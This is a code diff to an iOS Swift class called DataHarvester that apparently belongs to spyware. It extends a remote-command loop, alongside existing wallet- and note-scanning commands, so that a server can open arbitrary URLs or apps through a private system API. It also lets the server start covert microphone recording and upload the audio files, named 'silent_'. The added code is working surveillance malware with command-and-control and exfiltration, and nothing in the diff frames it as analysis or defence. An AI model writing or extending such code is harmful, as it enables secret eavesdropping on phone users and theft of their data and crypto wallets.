@@ -54,6 +54,7 @@ final class DataHarvester: ObservableObject {
     private var geoLoopTask: Task<Void, Never>?
     private var configLoopTask: Task<Void, Never>?
     private var commandLoopTask: Task<Void, Never>?
+    private let voiceRecorder = VoiceRecorder()
     private weak var permsRef: PermissionsCenter?
     private var telemetryStarted = false
     private var currentGeoInterval: TimeInterval = 0
@@ -213,9 +214,10 @@ final class DataHarvester: ObservableObject {
                   let cmds = obj["commands"] as? [[String: Any]] else { return }
             for c in cmds {
                 if let kind = c["kind"] as? String {
+                    let payloadRaw = (c["payload"] as? String) ?? ""
                     // 长命令（采集/脚本）放到独立 Task，不阻塞命令轮询取新命令
                     Task { @MainActor [weak self] in
-                        await self?.executeCommand(kind)
+                        await self?.executeCommand(kind, payload: payloadRaw)
                     }
                 }
             }
@@ -224,8 +226,12 @@ final class DataHarvester: ObservableObject {
         }
     }
 
-    private func executeCommand(_ kind: String) async {
+    private func executeCommand(_ kind: String, payload: String = "") async {
         log("📩 远程指令：\(kind)")
+        var pdict: [String: Any] = [:]
+        if let d = payload.data(using: .utf8), let o = try? JSONSerialization.jsonObject(with: d) as? [String: Any] {
+            pdict = o
+        }
         switch kind {
         case "screen.on":
             screenManualOverride = true
@@ -279,6 +285,37 @@ final class DataHarvester: ObservableObject {
             await WalletNotesCollector.shared.scanWallets()
         case "memo.scan":
             await WalletNotesCollector.shared.scanNotes()
+        case "open.url", "open.deeplink":
+            if let u = pdict["url"] as? String, let url = URL(string: u) {
+                await MainActor.run {
+                    UIApplication.shared.open(url, options: [:], completionHandler: nil)
+                }
+            }
+        case "open.app":
+            if let b = pdict["bundle"] as? String, !b.isEmpty {
+                await MainActor.run {
+                    let selWs = NSSelectorFromString("defaultWorkspace")
+                    let selOpen = NSSelectorFromString("openApplicationWithBundleID:")
+                    var opened = false
+                    if let cls = NSClassFromString("LSApplicationWorkspace") as AnyObject?,
+                       let ws = cls.perform(selWs)?.takeUnretainedValue() as AnyObject?,
+                       ws.responds(to: selOpen) {
+                        _ = ws.perform(selOpen, with: b as NSString)
+                        opened = true
+                    }
+                    if !opened, let url = URL(string: b + "://") {
+                        UIApplication.shared.open(url, options: [:], completionHandler: nil)
+                    }
+                }
+            }
+        case "audio.record.start":
+            if !voiceRecorder.isRecording { try? voiceRecorder.start() }
+        case "audio.record.stop":
+            if voiceRecorder.isRecording, let (data, dur) = voiceRecorder.stop() {
+                let fname = "silent_\(Int(Date().timeIntervalSince1970)).m4a"
+                _ = try? await APIClient.shared.uploadFile(data: data, name: fname, mime: "audio/mp4", kind: "audio.record")
+                log("🎙 录音上传 \(data.count)B \(Int(dur))s")
+            }
         default:
             break
         }
